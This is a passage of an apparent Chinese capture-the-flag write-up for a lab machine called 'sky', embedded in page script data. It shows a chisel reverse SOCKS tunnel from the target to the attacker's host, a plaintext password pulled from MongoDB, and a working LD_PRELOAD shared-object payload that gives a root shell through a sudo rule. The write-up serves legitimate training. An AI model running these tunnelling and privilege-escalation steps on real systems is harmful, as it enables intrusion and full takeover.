-tnlu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Netid     State      Recv-Q     Send-Q              Local Address:Port            Peer Address:Port     Process     \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>udp       UNCONN     0          0                   127.0.0.53%lo:53                   0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>udp       UNCONN     0          0               10.10.141.52%eth0:68                   0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          4096                127.0.0.53%lo:53                   0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          128                       0.0.0.0:22                   0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          70                      127.0.0.1:33060                0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          511                     127.0.0.1:9000                 0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          4096                    127.0.0.1:27017                0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          151                     127.0.0.1:3306                 0.0.0.0:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          511                             *:80                         *:*                    \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tcp       LISTEN     0          128                          [::]:22                      [::]:*                    \u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"反向代理\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#反向代理\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>反向代理\u003C/h2>\n\u003Cp>kali启动服务端\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>chisel server -p 8888 --reverse\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024/11/16 21:28:51 server: Reverse tunnelling enabled\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024/11/16 21:28:51 server: Fingerprint CPyZ11V0OUg5OOq3hTjFuiTChTaWgj0fUQFRwWyvdTU=\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024/11/16 21:28:51 server: Listening on http://0.0.0.0:8888\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024/11/16 21:30:07 server: session#1: Client version (1.10.1) differs from server version (1.10.1-0kali1)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024/11/16 21:30:07 server: session#1: tun: proxy#R:127.0.0.1:1080=>socks: Listening\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>目标机器启动客户端\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>www-data@sky:/tmp$ ./chisel client 10.17.5.121:8888 R:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>socks\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>大致流程\u003C/p>\n\u003Cp>kali启动服务端，目标机器连接服务端， 服务端启动一个socks代理\nproxychains \u003Ccode>127.0.0.1:1080\u003C/code> 进行内网渗透\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>root@HACK ~# proxychains rustscan -a 127.0.0.1 -p 27017\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>ProxyChains-3.1 (http://proxychains.sf.net)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \\ |  `| |\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| .-. \\| {_} |.-._} } | |  .-._} }\\     }/  /\\  \\| |\\  |\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>The Modern Day Port Scanner.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>________________________________________\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>: http://discord.skerritt.blog         :\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>: https://github.com/RustScan/RustScan :\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan> --------------------------------------\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Scanning ports: The virtual equivalent of knocking on doors.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[~] The config file is expected to be at \"/root/.rustscan.toml\"\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|S-chain|-&#x3C;>-127.0.0.1:1080-&#x3C;>&#x3C;>-127.0.0.1:27017-&#x3C;>&#x3C;>-OK\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Open 127.0.0.1:27017\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[~] Starting Script(s)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[~] Starting Nmap 7.80 ( https://nmap.org ) at 2024-11-16 21:50 HKT\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Initiating SYN Stealth Scan at 21:50\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Scanning localhost (127.0.0.1) [1 port]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Completed SYN Stealth Scan at 21:50, 0.02s elapsed (1 total ports)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Nmap scan report for localhost (127.0.0.1)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Host is up, received localhost-response (0.000065s latency).\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Scanned at 2024-11-16 21:50:45 HKT for 0s\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>PORT      STATE  SERVICE REASON\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>27017/tcp closed mongod  reset ttl 64\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Read data files from: /usr/bin/../share/nmap\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Nmap done: 1 IP address (1 host up) scanned in 0.09 seconds\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>           Raw packets sent: 1 (44B) | Rcvd: 2 (84B)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>$ mongo --port 27017\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>MongoDB shell version v4.4.6\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>connecting to: mongodb://127.0.0.1:27017/?compressors=disabled&#x26;gssapiServiceName=mongodb\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Implicit session: session { \"id\" : UUID(\"65039ed9-60ef-4a2c-a5d3-9271c3de8923\") }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>MongoDB server version: 4.4.6\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>MongoDB server version: 4.4.6\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>show databases;\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>admin   0.000GB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>backup  0.000GB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>config  0.000GB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>local   0.000GB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>use backup;\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>switched to db backup\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>show tables;\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>collection\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>user\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>select * from user;\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uncaught exception: SyntaxError: unexpected token: identifier :\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>@(shell):1:14\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>show collections\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>collection\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>user\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>db.user.find()\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>{ \"_id\" : ObjectId(\"60ae2661203d21857b184a76\"), \"Month\" : \"Feb\", \"Profit\" : \"25000\" }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>{ \"_id\" : ObjectId(\"60ae2677203d21857b184a77\"), \"Month\" : \"March\", \"Profit\" : \"5000\" }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>{ \"_id\" : ObjectId(\"60ae2690203d21857b184a78\"), \"Name\" : \"webdeveloper\", \"Pass\" : \"BahamasChapp123!@#\" }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>{ \"_id\" : ObjectId(\"60ae26bf203d21857b184a79\"), \"Name\" : \"Rohit\", \"EndDate\" : \"December\" }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>{ \"_id\" : ObjectId(\"60ae26d2203d21857b184a7a\"), \"Name\" : \"Rohit\", \"Salary\" : \"30000\" }\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>webdeveloper@sky:/$ whoami\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>whoami\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>webdeveloper\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>webdeveloper\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>webdeveloper@sky:/$ sudo -l\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>sudo -l\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Matching Defaults entries for webdeveloper on sky:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    env_reset, mail_badpass,\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\\:/usr/bin\\:/sbin\\:/bin\\:/snap/bin,\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    env_keep+=LD_PRELOAD\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>User webdeveloper may run the following commands on sky:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"rootshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#rootshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>rootshell\u003C/h2>\n\u003Cp>\u003Ca href=\"https://whitecr0wz.github.io/posts/LD_PRELOAD/\" target=\"_blank\" rel=\"noopener noreferrer\">https://whitecr0wz.github.io/posts/LD_PRELOAD/\u003C/a>\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>webdeveloper@sky:~$ sudo -l\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>sudo -l\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Matching Defaults entries for webdeveloper on sky:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    env_reset, mail_badpass,\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\\:/usr/bin\\:/sbin\\:/bin\\:/snap/bin,\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    env_keep+=LD_PRELOAD\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>User webdeveloper may run the following commands on sky:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>webdeveloper@sky:~$ file /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>file /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/usr/bin/sky_backup_utility: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=e1edd422e86d9c4cdb136d11a2dfbda966aa326d, for GNU/Linux 3.2.0, not stripped\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>webdeveloper@sky:~$ strings /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>strings /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/lib64/ld-linux-x86-64.so.2\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>puts\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>printf\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>system\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__cxa_finalize\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__libc_start_main\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>libc.so.6\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_ITM_deregisterTMCloneTable\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__gmon_start__\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_ITM_registerTMCloneTable\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>u/UH\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[]A\\A]A^A_\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Sky Backup Utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Now attempting to backup Sky\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Backup failed!\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Check your permissions!\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Backup successful!\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>;*3$\"\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>GCC: (Debian 10.2.1-6) 10.2.1 20210110\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>crtstuff.c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>deregister_tm_clones\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__do_global_dtors_aux\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>completed.0\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__do_global_dtors_aux_fini_array_entry\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>frame_dummy\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__frame_dummy_init_array_entry\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>sky.c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__FRAME_END__\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__init_array_end\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_DYNAMIC\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__init_array_start\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__GNU_EH_FRAME_HDR\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_GLOBAL_OFFSET_TABLE_\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__libc_csu_fini\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_ITM_deregisterTMCloneTable\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>puts@GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_edata\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>system@GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>printf@GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__libc_start_main@GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__data_start\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__gmon_start__\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__dso_handle\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_IO_stdin_used\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__libc_csu_init\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__bss_start\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>main\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__TMC_END__\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>_ITM_registerTMCloneTable\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>__cxa_finalize@GLIBC_2.2.5\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.symtab\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.strtab\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.shstrtab\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.interp\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.note.gnu.build-id\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.note.ABI-tag\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.gnu.hash\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.dynsym\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.dynstr\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.gnu.version\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.gnu.version_r\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.rela.dyn\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.rela.plt\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.init\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.plt.got\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.text\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.fini\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.rodata\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.eh_frame_hdr\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.eh_frame\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.init_array\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.fini_array\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.dynamic\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.got.plt\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.data\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.bss\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.comment\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Ccode>tar``/var/www/html/``/root/.backup/\u003C/code>\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>#include &#x3C;stdio.h>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>#include &#x3C;sys/types.h>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>#include &#x3C;stdlib.h>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>void _init() {\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>unsetenv(\"LD_PRELOAD\");\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>setgid(0);\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>setuid(0);\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>system(\"/bin/bash\");\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>}\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>gcc exploit.c -o exploit -fPIC -shared -nostartfiles -w\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>sudo LD_PRELOAD=/tmp/exploit /usr/bin/sky_backup_utility\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>root@sky:/tmp# whoami;hostname;id;ip a\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>root\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>sky\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uid=0(root) gid=0(root) groups=0(root)\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#知识点回顾\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>知识点回顾\u003C/h2>\n\u003Col>\n\u003Cli>任意文件上传\u003C/li>\n\u003Cli>通过 MongoDB 数据库中的明文加密进行权限提升\u003Ccode>backup\u003C/code>\u003C/li>\n\u003Cli>通过滥用环境变量进行权限提升\u003Ccode>LD_PRELOAD\u003C/code>\u003C/li>\n\u003C/ol>\n\u003Ch2 id=\"总结\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#总结\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>总结\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"cms识别",text:"cms识别",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"反向代理",text:"反向代理",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"总结",text:"总结",depth:2}],newerPost:{title:"relevant-thm",url:"/posts/2024/relevant/"},olderPost:{title:"tomghost",url:"/posts/2024/tomghost/"}},uses:{params:["slug"]}}],
 							form: null,
 							error: null
 						});
